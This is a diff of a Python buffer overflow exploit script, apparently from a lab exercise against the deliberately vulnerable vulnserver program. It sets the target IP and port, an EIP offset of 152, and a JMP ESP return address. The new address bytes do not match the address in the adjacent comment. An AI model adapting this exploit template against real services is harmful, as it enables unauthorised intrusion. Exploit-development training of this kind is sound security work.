@@ -4,10 +4,10 @@ import socket
 TARGET_IP   = "10.10.4.64"  # CHANGE
 TARGET_PORT = 9999
 
-OFFSET_EIP  = 152          # CHANGE
+OFFSET_EIP  = 152           # CHANGE
 # Example from your lab; MUST be updated using vulnserver / mona output on each machine
 #  0x745C14A7 = \xA7\x14\x5C\x74
-JMP_ESP     = b"\xCC\x14\x5C\x74"  # CHANGE: little‑endian address of JMP ESP in myvuln.dll
+JMP_ESP     = b"\xA7\x14\x37\x74"  # CHANGE: little‑endian address of JMP ESP in myvuln.dll
 
 def main():
     padding = b"A" * OFFSET_EIP
